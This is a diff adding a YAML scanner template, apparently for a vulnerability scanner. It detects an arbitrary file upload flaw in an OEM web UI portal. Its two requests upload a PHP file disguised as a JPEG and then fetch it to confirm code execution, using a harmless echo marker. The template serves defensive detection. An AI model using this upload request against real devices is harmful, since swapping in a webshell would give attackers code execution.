@@ -1,0 +1,112 @@
+Checked: false
+Id: 0
+VulnIde: vuln-Tss-2300
+CVEId: ""
+PrivilegeVuln: 0
+ScanCategory: web
+DetectMethod: real-poc
+Enabled: true
+Level: high
+RequestConfigs:
+  - Method: POST
+    Url: /webui/?bkg_flag=0&btn_color=337ab7&check_btn_color&des=undefined&g=aaa_portal_auth_adv_submit&suffix=.php&tab_name=%E5%B9%BF%E5%91%8A%E6%A8%A1%E6%9D%BF&welcome_word=%E5%B9%BF%E5%91%8A%E6%A8%A1%E6%9D%BF
+    Headers: |-
+      Content-Type: multipart/form-data; boundary=---------------------------tsstesttsstesttsstest
+      SL-CE-SUID: 1214
+    PostData: |-
+      -----------------------------tsstesttsstesttsstest
+      Content-Disposition: form-data; name="name"
+
+      logan
+      -----------------------------tsstesttsstesttsstest
+      Content-Disposition: form-data; name="id"
+
+      id
+      -----------------------------tsstesttsstesttsstest
+      Content-Disposition: form-data; name="adv_logo_file"; filename="111.php"
+      Content-Type: image/jpeg
+
+      <?php echo "TssR4ndStr";?>
+      -----------------------------tsstesttsstesttsstest--
+    AdditionalParams: ""
+    Remark: 第1步：来源 POC 原始请求（匹配语义原样保留）
+    ExecuteCondition: ""
+  - Method: GET
+    Url: /auth/portal/adv/images/advLogo.php
+    Headers: ""
+    PostData: ""
+    AdditionalParams: ""
+    Remark: 第2步：来源 POC 原始请求（匹配语义原样保留）
+    ExecuteCondition: ""
+MatchRules:
+  - MatchType: status
+    ResponseIndex: -1
+    Target: status
+    Condition: equals
+    Content: "200"
+    Logic: ""
+    SpecialRules: []
+  - MatchType: text
+    ResponseIndex: -1
+    Target: body
+    Condition: contains_all
+    Content: success","adv_logo
+    Logic: and
+    SpecialRules: []
+  - MatchType: status
+    ResponseIndex: 1
+    Target: status
+    Condition: equals
+    Content: "200"
+    Logic: ""
+    SpecialRules: []
+  - MatchType: text
+    ResponseIndex: 1
+    Target: body
+    Condition: contains_all
+    Content: TssR4ndStr
+    Logic: and
+    SpecialRules: []
+TestDepth: single-domain
+Verification: unverified
+Confidence: 80
+Author: TestSecScan
+CweId: CWE-200
+CvssScore: "7.5"
+Fingerprint: ""
+Lang:
+  - php
+Tags:
+  - upload
+TagStatus: auto
+TagSource: auto
+CvssVector: ""
+DefaultLanguage: cn
+Languages:
+  cn:
+    Name: oem厂商-webui-任意文件上传_exp
+    Description: |-
+      判定依据：状态码 200；响应体包含 success","adv_logo；状态码 200；响应体包含 TssR4ndStr（沿用来源 POC 的匹配语义）。
+      特征随目标版本/部署变化时可能漏报；命中后建议人工复核确认。
+    Solution: 升级到官方修复版本；对相关接口增加鉴权与参数校验；命中后按漏洞类型处置。
+    AffectedProducts: oem-aaa-portal-auth-adv-submit-upload
+  en:
+    Name: oem-aaa-portal-auth-adv-submit-upload
+    Description: |-
+      Judged with the source POC match semantics: status == 200 and response contains "success","adv_logo" and status == 200 and response contains "TssR4ndStr".
+      Misses when the response signature changes by version; review after a hit.
+    Solution: Upgrade to the official fixed version; add authentication and parameter validation; remediate by vulnerability type after a hit.
+    AffectedProducts: oem-aaa-portal-auth-adv-
+PocType: yaml
+AddTime: 2026-10-02T00:00:00+08:00
+References: https://www.cnvd.org.cn/
+TestConfig:
+  RequestSource: ""
+  ForceHttps: false
+  EngineNode: ""
+  RequestData: ""
+  ResponseData: ""
+PocNum: 2
+SearchText: ""
+Hash: ""
+Vip: 0
